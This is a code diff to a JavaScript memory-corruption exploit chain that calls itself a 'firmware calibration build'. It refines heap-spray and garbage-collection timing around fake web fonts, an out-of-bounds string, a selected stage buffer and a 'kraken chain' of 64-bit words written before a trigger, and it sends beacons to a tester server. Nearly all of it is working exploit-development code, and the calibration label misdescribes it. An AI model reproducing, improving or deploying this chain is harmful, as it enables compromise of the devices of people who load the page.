@@ -1,14 +1,31 @@
 // Galberik Userland 2.0 (Andrew-dll, MIT) adapted for Kraken + Inkjet experimental chain.
 // Experimental firmware calibration build: sends beacons/logs to the host/Tester server.
 //#region FinalRound
-function gcPressure(small) {
-  // Initial autoCalibrate still uses the validated 48MB pressure to reclaim
-  // the leaked StringImpl chunk. Subsequent fresh rounds only need to collect
-  // tiny objects; use 24MB there to leave headroom on the full Inkjet page.
-  const scale = small ? 0.5 : 1;
-  for (let i = 0; i < Math.ceil(32 * scale); i += 1) new Uint8Array(0x1000);
-  for (let i = 0; i < Math.ceil(64 * scale); i += 1) new Array(32768).fill(13.37);
-  for (let i = 0; i < Math.ceil(32 * scale); i += 1) new Uint8Array(0x100000);
+async function gcPressure(small) {
+  // Allocate small batches with event-loop yields and stop as soon as the
+  // FinalizationRegistry sentinel is collected. This gets a real GC without
+  // leaving a 25MB pressure block resident for the next round to trip over.
+  let collected = false;
+  let registry = null;
+  if (typeof FinalizationRegistry === 'function') {
+    try {
+      registry = new FinalizationRegistry(() => { collected = true; });
+      (function () {
+        const token = { krakenGcToken: 1 };
+        registry.register(token, 0);
+      })();
+    } catch (e) { registry = null; }
+  }
+  const maxArrays = 128;
+  const batchSize = 1;
+  let i = 0;
+  while (i < maxArrays) {
+    const n = Math.min(batchSize, maxArrays - i);
+    for (let k = 0; k < n; k += 1) new Array(32768).fill(13.37);
+    i += n;
+    await Promise.resolve();
+    if (collected) break;
+  }
   if (typeof globalThis.gc === 'function') {
     try {
       globalThis.gc();
@@ -106,10 +123,11 @@ function cleanTail(U, O, m) {
 async function freshRound(s, bytes, label, headerCount) {
   const L = activeLayout();
   try { if (s.face && document.fonts && typeof document.fonts.delete === 'function') document.fonts.delete(s.face); } catch (e) {}
+  s.face = null;
   s.spray = null;
   s.tableSpray = null;
   globalThis.__labState = null;
-  gcPressure(true);
+  await gcPressure(true);
   const spray2 = [];
   for (let i = 0; i < s.runtime.finalSpray; i += 1) spray2.push(bytesToFlatString(bytes));
   const family2 = 'galberik_2_0_fake_font_' + label;
@@ -315,6 +333,9 @@ async function runDirectActions(s) {
   }
   if (!stageBuf) { logger.error('[LAB] no stage buffer found'); expBeacon('EXP_FAIL', 'stage=scan|no_stage_buffer'); return { ok: false, verdict: 'galberik: no stage buffer', experimental: true, engine: 'galberik' }; }
   s.oobStr = null;
+  // Drop the 200+ unused marker buffers/map now that the 48-page stage has
+  // been selected; otherwise they stay live through the init fresh round.
+  globalThis.__labBuffers = null;
 
   const segViews = segBufs.map((b) => new DataView(b.buffer, b.byteOffset, b.byteLength));
   const stageSize = segBufs.length * 0x1000;
@@ -461,6 +482,7 @@ async function runDirectActions(s) {
       return res;
     }
     try { if (s.face && document.fonts && typeof document.fonts.delete === 'function') document.fonts.delete(s.face); } catch (e) {}
+    s.face = null;
     const family2 = 'galberik_2_0_fake_font_fr_' + label + '_' + (++doTrigger.counter);
     logger.info(`[LAB] ${label} trigger start family=${family2} words=${words.length}`);
     const res = runFinalRound(s.runtime, family2);
@@ -582,6 +604,7 @@ async function runDirectActions(s) {
     if (CHAIN_OFF + all.length * 8 > stageSize) throw new Error('kraken chain too big words=' + all.length);
     for (let i = 0; i < all.length; i += 1) stageSetU64(CHAIN_OFF + i * 8, all[i]);
     try { if (s.face && document.fonts && typeof document.fonts.delete === 'function') document.fonts.delete(s.face); } catch (e) {}
+    s.face = null;
     const family2 = 'galberik_2_0_fake_font_kr_' + label + '_' + (++krakenCounter);
     const verbose = /^r(1[2-9][0-9]|[2-9][0-9][0-9])$/.test(label);
     if (verbose) logger.info(`[KR] trig-start ${label} words=${all.length}`);
@@ -876,6 +899,7 @@ async function krakenGalberikMain(probeSource) {
         'globalThis.__krakenProbeState=function(){if(typeof p756!=="undefined")return p756;if(typeof p1410!=="undefined")return p1410;return null;};'
     );
     factory();
+    globalThis.POC_SOURCE = null;
     if (typeof globalThis.poc_run !== 'function') throw new Error('probe compile failed (no poc_run)');
     logger.info(`Galberik experimental probe loaded: ${globalThis.POC_SCRIPT || '?'} rounds=${globalThis.POC_ROUNDS || '?'}`);
     const s = await autoCalibrate();
